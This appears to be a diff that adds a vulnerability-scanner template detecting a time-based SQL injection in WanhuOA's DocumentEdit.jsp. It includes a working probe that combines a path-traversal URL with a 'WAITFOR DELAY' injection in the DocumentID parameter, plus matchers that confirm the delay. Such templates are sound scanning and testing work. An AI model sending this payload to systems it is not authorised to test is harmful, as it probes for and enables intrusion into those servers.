@@ -1,0 +1,27 @@
+id: wanhu-documentedit-sqli
+info:
+  name: WanhuOA DocumentEdit.jsp - SQL Injection
+  severity: high
+  tags:
+  - time-based-sqli
+  - wanhu
+  - sqli
+  - vuln
+requests:
+- raw:
+  - '@timeout: 15s
+
+    GET /defaultroot/iWebOfficeSign/OfficeServer.jsp/../../public/iSignatureHTML.jsp/DocumentEdit.jsp?DocumentID=1'';WAITFOR%20DELAY%20''0:0:7''--
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=7
+    - status_code == 200
+    - contains_all(body, "iSignature", "DoYFSignature")
+    condition: and
